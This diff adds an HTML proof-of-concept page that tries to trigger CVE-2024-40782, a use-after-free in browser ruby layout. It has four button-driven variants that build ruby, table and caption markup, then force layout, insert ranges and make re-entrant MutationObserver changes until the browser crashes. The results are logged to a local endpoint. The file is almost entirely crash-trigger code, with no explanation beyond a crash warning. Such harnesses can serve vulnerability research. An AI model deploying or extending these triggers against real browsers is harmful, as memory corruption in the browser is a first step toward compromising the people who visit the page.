@@ -1,0 +1,208 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>S21</title></head>
+<body style="background:#111;color:#0f0;font-family:monospace;padding:10px">
+<h2>S21: CVE-2024-40782 Ruby Layout UAF</h2>
+<p style="color:#f00;font-size:18px">WARNING: This test MAY CRASH the browser!</p>
+<p>Tests CSS ruby layout bug. Click button to start.</p>
+<button id="b1" onclick="testA()" style="font-size:22px;padding:10px 30px;background:#f00;color:#fff;border:none;margin:5px">A: Basic Ruby Crash</button>
+<button id="b2" onclick="testB()" style="font-size:22px;padding:10px 30px;background:#f80;color:#fff;border:none;margin:5px">B: Table+Caption</button>
+<button id="b3" onclick="testC()" style="font-size:22px;padding:10px 30px;background:#ff0;color:#000;border:none;margin:5px">C: Soft Trigger</button>
+<button id="b4" onclick="testD()" style="font-size:22px;padding:10px 30px;background:#0f0;color:#000;border:none;margin:5px">D: MutationObserver</button>
+<div id="s" style="font-size:12px;margin-top:10px;white-space:pre;max-height:60vh;overflow-y:auto"></div>
+<div id="target" style="position:absolute;left:-9999px;top:0;width:100px;height:100px;overflow:hidden"></div>
+<script>
+function L(s){
+  s=String(s).replace(/[\x00-\x1f]/g,function(c){return '\\x'+('0'+c.charCodeAt(0).toString(16)).slice(-2);});
+  try{var x=new XMLHttpRequest();x.open("POST","/log",false);x.setRequestHeader("Content-Type","application/json");x.send('{"msg":"'+s.replace(/[\\"]/g,function(c){return '\\'+c;})+'"}');}catch(e){}
+  document.getElementById("s").textContent+=s+"\n";
+}
+
+// Test A: Basic ruby crash PoC from bugzilla
+function testA(){
+  L("=== S21-A: Basic Ruby Crash ===");
+  var t=document.getElementById("target");
+
+  // From minimized test case: ruby with position:absolute, rb/span/div, rt
+  t.innerHTML='<ruby style="position:absolute"><rb><span>base with <div>forced</div> line break</span></rb><rt>annotation</rt></ruby>';
+  L("A: innerHTML set");
+
+  // Force layout
+  void t.offsetHeight;
+  L("A: layout forced");
+
+  // Try to read computed styles of ruby elements
+  try{
+    var ruby=t.querySelector("ruby");
+    var cs=getComputedStyle(ruby);
+    L("A: ruby display="+cs.display+" position="+cs.position);
+  }catch(e){L("A: "+e.message);}
+
+  // Try modifying the DOM to trigger cleanup
+  setTimeout(function(){
+    try{
+      var div=t.querySelector("div");
+      if(div){
+        div.style.display="inline";
+        void t.offsetHeight;
+        L("A: display changed, layout forced");
+      }
+
+      // Remove and re-add
+      var ruby2=t.querySelector("ruby");
+      if(ruby2){
+        t.removeChild(ruby2);
+        L("A: ruby removed");
+        void t.offsetHeight;
+        t.appendChild(ruby2);
+        L("A: ruby re-added");
+        void t.offsetHeight;
+        L("A: layout after re-add OK");
+      }
+    }catch(e){L("A: DOM manip err: "+e.message);}
+    L("=== S21-A DONE ===");
+  },100);
+}
+
+// Test B: Table+Caption variant (from bugzilla attachment description)
+function testB(){
+  L("=== S21-B: Table+Caption Ruby ===");
+  var t=document.getElementById("target");
+
+  t.innerHTML='<ruby style="position:absolute"><table><caption id="cap21">caption</caption><tr><td>cell</td></tr></table><rt>ann</rt></ruby>';
+  void t.offsetHeight;
+  L("B: initial layout OK");
+
+  setTimeout(function(){
+    try{
+      var cap=document.getElementById("cap21");
+      if(cap){
+        // Create a range and insert node — from bugzilla trigger
+        var range=document.createRange();
+        range.selectNodeContents(cap);
+        var newNode=document.createElement("span");
+        newNode.textContent="injected";
+        range.insertNode(newNode);
+        L("B: insertNode OK");
+        void t.offsetHeight;
+        L("B: layout after insert OK");
+
+        // Now try to remove the caption
+        cap.parentNode.removeChild(cap);
+        L("B: caption removed");
+        void t.offsetHeight;
+        L("B: layout after remove OK");
+      }
+    }catch(e){L("B: "+e.message);}
+    L("=== S21-B DONE ===");
+  },100);
+}
+
+// Test C: Soft trigger — try to get the misparenting without crash
+function testC(){
+  L("=== S21-C: Soft Trigger ===");
+  var t=document.getElementById("target");
+
+  // Multiple ruby elements with complex nesting
+  var html='';
+  for(var i=0;i<5;i++){
+    html+='<ruby style="display:block ruby;position:relative">';
+    html+='<rb><span>base'+i+' <div style="display:inline-block">inner'+i+'</div></span></rb>';
+    html+='<rt>rt'+i+'</rt>';
+    html+='</ruby>';
+  }
+  t.innerHTML=html;
+  void t.offsetHeight;
+  L("C: 5 rubies created");
+
+  // Dynamically modify each ruby
+  setTimeout(function(){
+    try{
+      var rubies=t.querySelectorAll("ruby");
+      for(var i=0;i<rubies.length;i++){
+        // Change display to trigger re-layout
+        rubies[i].style.display="ruby";
+        void t.offsetHeight;
+        rubies[i].style.display="block ruby";
+        void t.offsetHeight;
+      }
+      L("C: display toggled for all rubies OK");
+
+      // Add more children dynamically
+      for(var i=0;i<rubies.length;i++){
+        var div=document.createElement("div");
+        div.textContent="dynamic"+i;
+        rubies[i].querySelector("span").appendChild(div);
+      }
+      void t.offsetHeight;
+      L("C: dynamic children added OK");
+
+      // Now remove all inner divs
+      var divs=t.querySelectorAll("div");
+      for(var i=0;i<divs.length;i++){
+        try{divs[i].parentNode.removeChild(divs[i]);}catch(e){}
+      }
+      void t.offsetHeight;
+      L("C: inner divs removed OK");
+    }catch(e){L("C: "+e.message);}
+    L("=== S21-C DONE ===");
+  },100);
+}
+
+// Test D: Use MutationObserver to intercept DOM changes during ruby layout
+function testD(){
+  L("=== S21-D: MutationObserver + Ruby ===");
+  var t=document.getElementById("target");
+  t.innerHTML="";
+
+  var mutCount=0;
+  var mo=new MutationObserver(function(records){
+    mutCount+=records.length;
+    // During mutation callback, modify the DOM more (re-entrant)
+    if(mutCount<=5){
+      try{
+        var ruby=t.querySelector("ruby");
+        if(ruby){
+          var newRt=document.createElement("rt");
+          newRt.textContent="re-entrant-"+mutCount;
+          ruby.appendChild(newRt);
+        }
+      }catch(e){L("D: re-entrant err: "+e.message);}
+    }
+  });
+  mo.observe(t, {childList:true, subtree:true, characterData:true});
+
+  // Create ruby structure
+  t.innerHTML='<ruby style="position:absolute"><rb><span>hello <div>world</div></span></rb><rt>ann</rt></ruby>';
+  void t.offsetHeight;
+  L("D: initial ruby + MO, mutCount="+mutCount);
+
+  setTimeout(function(){
+    try{
+      // Trigger more mutations
+      var span=t.querySelector("span");
+      if(span){
+        for(var i=0;i<3;i++){
+          var d=document.createElement("div");
+          d.textContent="mut"+i;
+          span.appendChild(d);
+          void t.offsetHeight;
+        }
+      }
+      L("D: added 3 divs, mutCount="+mutCount);
+
+      // Remove ruby entirely
+      var ruby=t.querySelector("ruby");
+      if(ruby) t.removeChild(ruby);
+      void t.offsetHeight;
+      L("D: ruby removed, mutCount="+mutCount);
+    }catch(e){L("D: "+e.message);}
+
+    mo.disconnect();
+    L("D: MO disconnected, final mutCount="+mutCount);
+    L("=== S21-D DONE ===");
+  },200);
+}
+</script>
+</body>
+</html>
